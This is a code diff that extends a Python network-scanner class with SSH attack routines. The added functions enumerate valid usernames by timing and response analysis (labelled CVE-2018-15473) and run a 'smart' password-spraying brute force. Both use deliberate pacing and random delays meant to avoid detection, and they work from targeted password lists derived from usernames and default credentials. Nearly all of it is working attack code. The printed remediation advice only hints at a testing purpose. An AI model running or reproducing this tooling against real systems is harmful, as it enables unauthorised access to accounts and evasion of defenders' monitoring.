@@ -880,13 +880,29 @@ class NetworkScanner:
         
         # CVE-2018-15473: User enumeration for OpenSSH 7.4
         if version == "7.4":
-            available_exploits.append({
-                'id': 'cve_2018_15473',
-                'name': 'CVE-2018-15473: SSH User Enumeration',
-                'description': 'Enumerate valid usernames via timing attack',
-                'risk': 'Medium',
-                'stealth': 'High'
-            })
+            available_exploits.extend([
+                {
+                    'id': 'cve_2018_15473_timing',
+                    'name': 'CVE-2018-15473: SSH User Enumeration (Timing)',
+                    'description': 'Enumerate valid usernames via timing attack',
+                    'risk': 'Medium',
+                    'stealth': 'High'
+                },
+                {
+                    'id': 'cve_2018_15473_advanced',
+                    'name': 'CVE-2018-15473: Advanced SSH User Enumeration',
+                    'description': 'Multi-method user enumeration with connection analysis',
+                    'risk': 'Medium',
+                    'stealth': 'High'
+                },
+                {
+                    'id': 'ssh_bruteforce_smart',
+                    'name': 'Smart SSH Brute Force Attack',
+                    'description': 'Intelligent password spraying with evasion techniques',
+                    'risk': 'High',
+                    'stealth': 'Medium'
+                }
+            ])
         
         # Legacy vulnerabilities for older versions
         if version in ["6.6", "5.3"] or (version and float(version) < 7.0):
@@ -978,8 +994,12 @@ class NetworkScanner:
         print(f"{'-'*60}")
         
         # Execute the appropriate exploit
-        if exploit['id'] == 'cve_2018_15473':
+        if exploit['id'] == 'cve_2018_15473_timing':
             return self.exploit_cve_2018_15473(host, ssh_info)
+        elif exploit['id'] == 'cve_2018_15473_advanced':
+            return self.exploit_cve_2018_15473_advanced(host, ssh_info)
+        elif exploit['id'] == 'ssh_bruteforce_smart':
+            return self.exploit_ssh_bruteforce_smart(host, ssh_info)
         elif exploit['id'] == 'legacy_scan':
             return self.exploit_legacy_ssh_scan(host, ssh_info)
         else:
@@ -1005,12 +1025,8 @@ class NetworkScanner:
             print(f"❌ Paramiko not available - cannot execute SSH-based exploits")
             return False
         
-        # Username lists to test
-        common_users = [
-            'root', 'admin', 'administrator', 'user', 'pi', 'ubuntu', 'centos',
-            'oracle', 'postgres', 'mysql', 'nginx', 'apache', 'www-data', 'guest',
-            'test', 'demo', 'ftp', 'mail', 'postfix', 'daemon'
-        ]
+        # Use username list from config
+        common_users = COMMON_USERNAMES[:20]  # Use first 20 for timing attack
         
         print(f"\n📋 Testing {len(common_users)} common usernames...")
         print(f"⏱️  Measuring authentication timing differences...")
@@ -1127,10 +1143,8 @@ class NetworkScanner:
         print(f"\n🔐 Testing Common Passwords")
         print(f"{'-'*40}")
         
-        common_passwords = [
-            'admin', 'password', '123456', 'root', 'toor', 'pass',
-            'administrator', '12345', 'qwerty', 'letmein'
-        ]
+        # Use password list from config
+        common_passwords = COMMON_PASSWORDS.copy()
         
         # Add username-based passwords
         for username in usernames:
@@ -1174,6 +1188,455 @@ class NetworkScanner:
             print(f"\n✅ No weak passwords found in limited test")
         
         return found_credentials
+    
+    def exploit_cve_2018_15473_advanced(self, host, ssh_info):
+        """
+        Advanced SSH User Enumeration using multiple detection methods.
+        More efficient than simple timing attacks.
+        
+        Args:
+            host (str): Target host
+            ssh_info (dict): SSH service information
+            
+        Returns:
+            bool: True if users found successfully
+        """
+        print(f"🔭 Advanced SSH User Enumeration Attack")
+        print(f"Target: {host} (OpenSSH {ssh_info.get('version', 'Unknown')})")
+        print(f"Method: Multi-vector user enumeration (timing + response analysis)")
+        
+        if not SSH_AVAILABLE:
+            print(f"❌ Paramiko not available - cannot execute SSH-based exploits")
+            return False
+        
+        # Use a more focused user list
+        target_users = COMMON_USERNAMES[:15]  # Focus on most common
+        print(f"\n📋 Testing {len(target_users)} high-priority usernames...")
+        
+        valid_users = []
+        user_results = {}
+        
+        import statistics
+        import threading
+        from concurrent.futures import ThreadPoolExecutor, as_completed
+        
+        def test_user_advanced(username):
+            """
+            Test a username using multiple detection methods.
+            """
+            results = {
+                'username': username,
+                'timing_samples': [],
+                'response_patterns': [],
+                'connection_behaviors': []
+            }
+            
+            # Multiple samples for statistical significance
+            for sample in range(5):
+                start_time = time.time()
+                response_size = 0
+                connection_state = 'unknown'
+                
+                try:
+                    client = paramiko.SSHClient()
+                    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+                    
+                    # Attempt connection with invalid password
+                    try:
+                        client.connect(
+                            hostname=host,
+                            port=22,
+                            username=username,
+                            password=f"invalid_password_{sample}",
+                            timeout=2,
+                            allow_agent=False,
+                            look_for_keys=False,
+                            compress=False
+                        )
+                        connection_state = 'unexpected_success'
+                    except paramiko.AuthenticationException as e:
+                        response_size = len(str(e))
+                        connection_state = 'auth_failed'
+                        results['response_patterns'].append(str(e))
+                    except paramiko.SSHException as e:
+                        connection_state = 'ssh_error'
+                        results['response_patterns'].append(str(e))
+                    except Exception as e:
+                        connection_state = 'connection_error'
+                    
+                    client.close()
+                    
+                except Exception:
+                    connection_state = 'failed_to_connect'
+                
+                end_time = time.time()
+                timing = end_time - start_time
+                
+                results['timing_samples'].append(timing)
+                results['connection_behaviors'].append(connection_state)
+                
+                # Small randomized delay to avoid detection
+                time.sleep(0.05 + (hash(username) % 100) / 1000.0)
+            
+            return results
+        
+        print(f"📋 Performing advanced enumeration...")
+        
+        # Use threading for faster execution
+        with ThreadPoolExecutor(max_workers=3) as executor:
+            future_to_user = {executor.submit(test_user_advanced, user): user for user in target_users}
+            
+            for i, future in enumerate(as_completed(future_to_user), 1):
+                user = future_to_user[future]
+                try:
+                    result = future.result()
+                    user_results[user] = result
+                    
+                    print(f"\r🔍 Progress: {i}/{len(target_users)} - Testing: {user:<12}", end="", flush=True)
+                except Exception as e:
+                    print(f"\n⚠️  Error testing {user}: {e}")
+        
+        print(f"\n\n📋 Advanced Analysis Results:")
+        print(f"{'-'*60}")
+        
+        # Analyze results using multiple criteria
+        timing_scores = {}
+        response_scores = {}
+        behavior_scores = {}
+        
+        all_timings = []
+        for user, data in user_results.items():
+            if data['timing_samples']:
+                avg_timing = statistics.mean(data['timing_samples'])
+                timing_scores[user] = avg_timing
+                all_timings.extend(data['timing_samples'])
+        
+        if len(all_timings) > 5:
+            timing_threshold = statistics.median(all_timings) + statistics.stdev(all_timings) * 0.3
+            
+            print(f"📋 Multi-Vector Analysis:")
+            print(f"   Timing Threshold: {timing_threshold:.3f}s")
+            
+            for user in sorted(timing_scores.keys(), key=lambda x: timing_scores[x], reverse=True):
+                data = user_results[user]
+                avg_timing = timing_scores[user]
+                
+                # Scoring system
+                score = 0
+                reasons = []
+                
+                # Timing analysis
+                if avg_timing > timing_threshold:
+                    score += 3
+                    reasons.append(f"Slow response ({avg_timing:.3f}s)")
+                
+                # Response pattern analysis
+                auth_failures = sum(1 for behavior in data['connection_behaviors'] if behavior == 'auth_failed')
+                if auth_failures >= 4:  # Consistent auth failures indicate valid user
+                    score += 2
+                    reasons.append("Consistent auth failures")
+                
+                # Response size consistency
+                if len(set(data['response_patterns'])) <= 2:  # Consistent error messages
+                    score += 1
+                    reasons.append("Consistent responses")
+                
+                # Determine if user is likely valid
+                confidence = "Low"
+                if score >= 4:
+                    confidence = "High"
+                    valid_users.append(user)
+                elif score >= 2:
+                    confidence = "Medium"
+                
+                status_emoji = "✅" if score >= 4 else ("🟡" if score >= 2 else "❌")
+                
+                print(f"   {status_emoji} {user:<12}: Score {score}/6, Confidence: {confidence}")
+                print(f"      Avg Timing: {avg_timing:.3f}s, Reasons: {', '.join(reasons) if reasons else 'Standard response'}")
+        
+        print(f"\n{'='*60}")
+        print(f"🏁 ADVANCED ENUMERATION RESULTS")
+        print(f"{'='*60}")
+        
+        if valid_users:
+            print(f"🎯 High-Confidence Valid Users: {len(valid_users)}")
+            for user in valid_users:
+                print(f"   ✓ {user}")
+            
+            print(f"\n🚀 Next Phase Options:")
+            print(f"   1. Smart password spraying on discovered users")
+            print(f"   2. Social engineering with confirmed usernames")
+            print(f"   3. Privilege escalation research for discovered accounts")
+            
+            # Offer immediate password attack
+            immediate_attack = input(f"\n❓ Launch smart brute force on valid users? (yes/no): ").lower().strip()
+            if immediate_attack == 'yes':
+                return self.smart_password_attack(host, valid_users)
+        else:
+            print(f"❌ No high-confidence users identified")
+            print(f"💡 This could indicate:")
+            print(f"   • Strong SSH hardening (timing attack mitigation)")
+            print(f"   • Custom SSH configuration")
+            print(f"   • Network-level protections")
+            print(f"   • Non-standard user account patterns")
+        
+        return len(valid_users) > 0
+    
+    def exploit_ssh_bruteforce_smart(self, host, ssh_info):
+        """
+        Smart SSH brute force with evasion and intelligence.
+        
+        Args:
+            host (str): Target host
+            ssh_info (dict): SSH service information
+            
+        Returns:
+            bool: True if credentials found
+        """
+        print(f"🧠 Smart SSH Brute Force Attack")
+        print(f"Target: {host} (OpenSSH {ssh_info.get('version', 'Unknown')})")
+        print(f"Method: Intelligent password spraying with evasion techniques")
+        
+        if not SSH_AVAILABLE:
+            print(f"❌ Paramiko not available - cannot execute SSH-based exploits")
+            return False
+        
+        # Step 1: Quick user enumeration
+        print(f"\n🔍 Step 1: Rapid User Discovery")
+        likely_users = self.rapid_user_enumeration(host)
+        
+        if not likely_users:
+            print(f"❌ No users identified. Trying default approach...")
+            likely_users = COMMON_USERNAMES[:10]
+        
+        # Step 2: Smart password spraying
+        print(f"\n🔐 Step 2: Smart Password Spraying")
+        return self.smart_password_attack(host, likely_users)
+    
+    def rapid_user_enumeration(self, host):
+        """
+        Rapid user enumeration using optimized techniques.
+        
+        Args:
+            host (str): Target host
+            
+        Returns:
+            list: List of likely valid usernames
+        """
+        likely_users = []
+        test_users = COMMON_USERNAMES[:12]  # Test top 12 most common
+        
+        import statistics
+        from concurrent.futures import ThreadPoolExecutor
+        
+        def quick_user_test(username):
+            """Quick user validation test."""
+            try:
+                start = time.time()
+                client = paramiko.SSHClient()
+                client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+                
+                try:
+                    client.connect(
+                        hostname=host,
+                        port=22,
+                        username=username,
+                        password="definitely_wrong_password_12345",
+                        timeout=1.5,
+                        allow_agent=False,
+                        look_for_keys=False
+                    )
+                    return username, time.time() - start, 'unexpected_success'
+                except paramiko.AuthenticationException:
+                    return username, time.time() - start, 'auth_failed'
+                except Exception:
+                    return username, time.time() - start, 'error'
+                finally:
+                    try:
+                        client.close()
+                    except:
+                        pass
+            except:
+                return username, 0, 'failed'
+        
+        print(f"   📋 Testing {len(test_users)} users for quick enumeration...")
+        
+        results = []
+        with ThreadPoolExecutor(max_workers=4) as executor:
+            futures = [executor.submit(quick_user_test, user) for user in test_users]
+            for future in futures:
+                results.append(future.result())
+        
+        # Analyze timing patterns
+        valid_results = [(user, timing) for user, timing, status in results 
+                        if status == 'auth_failed' and timing > 0]
+        
+        if len(valid_results) >= 5:
+            timings = [timing for _, timing in valid_results]
+            threshold = statistics.median(timings) + statistics.stdev(timings) * 0.2
+            
+            for user, timing in valid_results:
+                if timing > threshold:
+                    likely_users.append(user)
+                    print(f"   ✓ Likely valid: {user} ({timing:.3f}s)")
+        
+        return likely_users
+    
+    def smart_password_attack(self, host, usernames):
+        """
+        Smart password attack with evasion techniques.
+        
+        Args:
+            host (str): Target host
+            usernames (list): Target usernames
+            
+        Returns:
+            bool: True if credentials found
+        """
+        print(f"\n🚀 Smart Password Attack on {len(usernames)} users")
+        
+        # Smart password generation
+        smart_passwords = self.generate_smart_passwords(usernames)
+        
+        print(f"   📋 Generated {len(smart_passwords)} targeted passwords")
+        print(f"   ⏱️  Using evasion techniques to avoid detection")
+        
+        found_credentials = []
+        attempt_count = 0
+        max_attempts_per_user = 8  # Limit to avoid lockouts
+        
+        for username in usernames:
+            print(f"\n🎯 Targeting user: {username}")
+            
+            # Get user-specific passwords first
+            user_passwords = self.get_user_specific_passwords(username, smart_passwords)
+            
+            for i, password in enumerate(user_passwords[:max_attempts_per_user], 1):
+                print(f"\r   Attempt {i}/{max_attempts_per_user}: {password:<15}", end="", flush=True)
+                
+                if self.test_ssh_connection(host, username, password):
+                    found_credentials.append((username, password))
+                    print(f"\n   🎉 🚨 BREAKTHROUGH: {username}:{password} 🚨")
+                    break
+                
+                attempt_count += 1
+                
+                # Smart delays to avoid detection
+                if attempt_count % 3 == 0:
+                    time.sleep(1)  # Longer pause every 3 attempts
+                else:
+                    time.sleep(0.3)  # Short pause between attempts
+                
+                # Extra pause after failed attempts on same user
+                if i % 4 == 0:
+                    time.sleep(2)
+            
+            print()  # New line after user attempts
+            
+            # Pause between users
+            if username != usernames[-1]:  # Not the last user
+                time.sleep(3)
+        
+        if found_credentials:
+            print(f"\n🚨 🎆 SYSTEM COMPROMISED! 🎆")
+            print(f"{'='*50}")
+            print(f"🔓 Valid SSH Credentials Found:")
+            for username, password in found_credentials:
+                print(f"   🚀 {username}:{password}")
+            
+            print(f"\n🚨 CRITICAL SECURITY BREACH CONFIRMED!")
+            print(f"🚑 Immediate Response Required:")
+            print(f"   1. 🚫 DISABLE these accounts immediately")
+            print(f"   2. 🔄 FORCE password reset for all users")
+            print(f"   3. 🔐 ENABLE SSH key authentication only")
+            print(f"   4. 🛡️  IMPLEMENT fail2ban immediately")
+            print(f"   5. 🗺 AUDIT all recent SSH access logs")
+            print(f"   6. 👥 CHECK for unauthorized user accounts")
+            
+        return len(found_credentials) > 0
+    
+    def generate_smart_passwords(self, usernames):
+        """
+        Generate smart password list based on common patterns and usernames.
+        
+        Args:
+            usernames (list): Target usernames
+            
+        Returns:
+            list: Smart password list
+        """
+        smart_passwords = COMMON_PASSWORDS.copy()
+        
+        # Add username-based passwords
+        for username in usernames:
+            smart_passwords.extend([
+                username,
+                username + '123',
+                username + '1',
+                username + '2024',
+                username + '2023',
+                username + '!',
+                username + '01',
+                username.capitalize(),
+                username.upper(),
+            ])
+        
+        # Add common variations
+        base_passwords = ['password', 'admin', '123456', 'root']
+        for base in base_passwords:
+            smart_passwords.extend([
+                base + '123',
+                base + '!',
+                base + '2024',
+                base.capitalize()
+            ])
+        
+        # Remove duplicates while preserving order
+        seen = set()
+        unique_passwords = []
+        for password in smart_passwords:
+            if password not in seen:
+                seen.add(password)
+                unique_passwords.append(password)
+        
+        return unique_passwords
+    
+    def get_user_specific_passwords(self, username, all_passwords):
+        """
+        Get user-specific passwords prioritized for the given username.
+        
+        Args:
+            username (str): Target username
+            all_passwords (list): All available passwords
+            
+        Returns:
+            list: Prioritized password list for this user
+        """
+        # High priority: username-based passwords
+        high_priority = [
+            username,
+            username + '123',
+            username + '1',
+            username + '2024',
+            username.capitalize(),
+        ]
+        
+        # Medium priority: role-based passwords
+        role_passwords = []
+        if username in ['admin', 'administrator']:
+            role_passwords.extend(['admin', 'administrator', 'password', 'admin123'])
+        elif username == 'root':
+            role_passwords.extend(['root', 'toor', 'rootpass', 'root123'])
+        elif username in ['pi', 'raspberry']:
+            role_passwords.extend(['raspberry', 'pi'])
+        
+        # Combine and prioritize
+        prioritized = high_priority + role_passwords
+        
+        # Add remaining passwords
+        remaining = [p for p in all_passwords if p not in prioritized]
+        
+        return prioritized + remaining
     
     def exploit_legacy_ssh_scan(self, host, ssh_info):
         """
